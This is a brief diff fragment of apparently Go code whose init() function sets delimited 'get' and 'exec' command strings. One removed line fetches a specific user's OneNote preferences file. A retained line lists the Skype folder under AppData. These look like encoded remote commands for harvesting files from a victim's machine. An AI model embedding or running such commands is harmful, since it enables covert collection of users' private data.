@@ -38,7 +38,6 @@ func init() {
 		if field == '○' {
 		       
 
-			center = "^^_^^`get`C:\Users\bigtone\AppData\Roaming\Microsoft\OneNote\16.0\Preferences.dat`^^_^^"
 			center = "^^_^^`exec`dir %appdata%\Skype`^^_^^"
 			n++
 		}
